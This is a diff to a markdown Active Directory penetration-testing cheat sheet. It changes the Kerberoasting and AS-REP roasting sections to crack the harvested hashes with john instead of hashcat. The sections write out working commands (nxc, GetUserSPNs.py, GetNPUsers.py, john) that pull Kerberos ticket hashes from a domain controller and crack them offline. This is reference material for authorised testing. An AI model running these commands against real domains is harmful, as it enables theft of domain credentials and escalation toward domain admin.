@@ -63,13 +63,13 @@ Import into BloodHound (CE) and run the built-in "Shortest paths to Domain Admin
 nxc ldap <DC> -u <USER> -p <PASS> --kerberoasting kerb.txt
 # or impacket
 GetUserSPNs.py -request -dc-ip <DC_IP> <DOMAIN>/<USER>:<PASS> -outputfile kerb.txt
-hashcat -m 13100 kerb.txt wordlist.txt
+john --format=krb5tgs kerb.txt --wordlist=/opt/wordlists/passwords/top10k.txt   # or hashcat -m 13100 on a GPU host
 ```
 
 **AS-REP Roasting** — accounts with `DONT_REQ_PREAUTH` yield a crackable `$krb5asrep$23$` blob with *no* creds needed if the username is known.
 ```
 GetNPUsers.py <DOMAIN>/ -usersfile users.txt -no-pass -dc-ip <DC_IP>
-hashcat -m 18200 asrep.txt wordlist.txt
+john --format=krb5asrep asrep.txt --wordlist=/opt/wordlists/passwords/top10k.txt   # or hashcat -m 18200
 ```
 
 **Targeted Kerberoasting** — with GenericAll/GenericWrite over a user, add an SPN, roast, then remove it.
